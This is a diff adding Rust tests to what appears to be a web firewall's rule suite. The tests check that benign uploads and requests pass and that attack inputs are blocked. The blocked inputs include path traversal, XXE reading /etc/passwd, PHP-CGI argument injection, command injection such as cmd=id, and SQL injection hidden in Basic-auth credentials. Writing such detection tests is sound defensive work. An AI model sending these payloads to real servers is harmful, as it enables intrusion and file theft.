@@ -376,6 +376,104 @@ fn known_holes_of_programs_are_closed() {
 }
 
 #[test]
+fn forms_of_many_holes_are_closed() {
+    let parts = "multipart/form-data; boundary=x";
+    let file = |name: &str, content: &str| {
+        format!("--x\r\nContent-Disposition: form-data; name=\"f\"; filename=\"{name}\"\r\nContent-Type: a/b\r\n\r\n{content}\r\n--x--\r\n")
+            .into_bytes()
+    };
+    let style = |space: &str| {
+        format!("<?xml version=\"1.0\"?><xsl:stylesheet xmlns:xsl=\"http://www.w3.org/1999/XSL/Transform\" xmlns:b=\"{space}\"/>")
+    };
+    let right = [
+        file("a.gif", "GIF89a <?xpacket begin?>"),
+        file("a.xml", "<!DOCTYPE a [<!ENTITY b SYSTEM \"chapter1.xml\"><!ENTITY c \"d\">]><a/>"),
+        file("a.xsl", &style("urn:schemas-microsoft-com:xslt")),
+        file("a.js", "// java.lang is a package\nlet a = 1;"),
+        file("a.java", "new java.lang.ProcessBuilder(a).start();"),
+        file("a.sql", "CREATE TABLE a (b int); INSERT INTO a VALUES (1);"),
+    ];
+    let wrong = [
+        (file("a.gif", "GIF89a<?php echo 'a'; ?>"), 202040),
+        (file("a.xml", "<?xml version='1.0'?>\n<!DOCTYPE a [<!ENTITY b SYSTEM \"/etc/passwd\">]><a/>"), 202041),
+        (file("a.xml", "<!DOCTYPE a [<!ENTITY % b SYSTEM 'http://a.example/b.dtd'> %b;]><a/>"), 202041),
+        (file("a.xsl", &style("java:java.lang.ProcessBuilder")), 202042),
+        (file("a.js", "new java.lang.ProcessBuilder([\"id\"]).start()"), 202043),
+        (file("a.sql", "INSERT INTO a VALUES(FILE_READ('http://a.example/b', NULL));"), 202044),
+    ];
+    check(
+        &right.each_ref().map(|body| ("POST /upload", parts, &body[..])),
+        &wrong.each_ref().map(|(body, rule)| ("POST /upload", parts, &body[..], *rule)),
+    );
+    check(
+        &[
+            ("GET /compare/v1.0...v1.1", "", b""),
+            ("GET /files/a..b/c", "", b""),
+            ("GET /docs/web-inf.html", "", b""),
+            ("GET /a%2fb/c", "", b""),
+            ("GET /?-1", "", b""),
+            ("GET /?a--b=1", "", b""),
+            ("POST /editor", FORM, b"cmd=ls&target=l1_Lw"),
+            ("POST /editor", FORM, b"command=GetFiles&name=id"),
+            ("POST /style", FORM, b"css=a+%7B+color:+red%3B+%7D+b+%7B+top:+0%3B+%7D"),
+            ("POST /a", JSON, br#"{"class":"a","as":"b","filter":"title|upper"}"#),
+            ("POST /a", "text/xml", b"<?xml version=\"1.0\"?><?xml-stylesheet href=\"a\"?><a>1 &lt;? 2</a>"),
+        ],
+        &[
+            ("GET /openam/oauth2/..;/ccversion/Version", "", b"", 202045),
+            ("GET /application/..%2F..%2Fetc", "", b"", 202045),
+            ("GET /a/%2e/%2e/b", "", b"", 202045),
+            ("GET /ui/..\\src\\getSettings.rsb", "", b"", 202045),
+            ("GET /images/gravatar../env.txt", "", b"", 202045),
+            ("GET /s/1/_/images/..::..::WEB-INF::web.xml", "", b"", 202045),
+            ("GET /?--configPath=/tmp/a", "", b"", 202046),
+            ("GET /?+--env=dev", "", b"", 202046),
+            ("POST /index.php?-d+allow_url_include%3d1", "", b"", 202046),
+            ("POST /index.php?%ADd+allow_url_include%3d1", "", b"", 202046),
+            ("POST /app/sys1.php", FORM, b"cmd=id", 202047),
+            ("POST /a", JSON, br#"{"command":"run","utilCmdArgs":"-c id"}"#, 202047),
+            ("POST /a", JSON, b"{\"uid\":\"a#;\\n}\\n}\\n}\\nload_module test;\"}", 202048),
+            ("POST /a", JSON, br#"{"config":{"as session":{"class":"a","__construct()":[[]]}}}"#, 202049),
+            ("POST /a", FORM, b"id=x%7Csystem&title=id", 202057),
+            ("POST /xmlrpc.php", "text/xml", b"<?xml version=\"1.0\"?><a><b><?php phpinfo(); ?></b></a>", 202058),
+            ("POST /a", JSON, br#"{"user":{"$func":"var_dump"}}"#, 202025),
+            ("GET /+CSCOU+/../+CSCOE+/files/file_list.json", "", b"", 202045),
+            ("GET /a/ssssss/..?b", "", b"", 202045),
+            ("POST /cgi-bin/a.cgi", FORM, b"brightness=$(echo%20a+2>&1)", 202022),
+            ("PUT /image?image=../../../../tmp/a.txt", "", b"", 202021),
+        ],
+    );
+}
+
+#[test]
+fn the_name_for_a_login_is_read_too() {
+    let firewall = Firewall::new(load(&source::engine()).unwrap_or_else(|errors| panic!("{}", errors[0])));
+    let passes = |login: &[u8]| {
+        let (mut worker, mut inspection) = Default::default();
+        let head = Request {
+            method: b"GET",
+            target: b"/a",
+            protocol: b"HTTP/1.1",
+            headers: &[(b"Host", b"shop.example"), (b"Authorization", login)],
+            client: "203.0.113.9:40000".parse().unwrap(),
+            server: "203.0.113.1:443".parse().unwrap(),
+            watch: false,
+            purpose: Purpose::Page,
+            is_counted: false,
+        };
+        let head = firewall.request_head(&mut worker, &mut inspection, &head);
+        let body = firewall.request_body(&mut worker, &mut inspection, b"");
+        firewall.finish(&mut worker, &mut inspection);
+        matches!((head, body), (Verdict::Pass, Verdict::Pass))
+    };
+    // ann@example.com:a, ';ls;':a and '','',sleep(6));#:a
+    assert!(passes(b"Basic YW5uQGV4YW1wbGUuY29tOmE="));
+    assert!(!passes(b"Basic Jztsczsn OmE="));
+    assert!(!passes(b"Basic JztsczsnOmE="));
+    assert!(!passes(b"Basic JycsJycsc2xlZXAoNikpOyM6YQ=="));
+}
+
+#[test]
 fn a_program_that_looks_for_holes_says_so() {
     let firewall = Firewall::new(load(&source::engine()).unwrap_or_else(|errors| panic!("{}", errors[0])));
     let told = |name: &str| -> Vec<u32> {
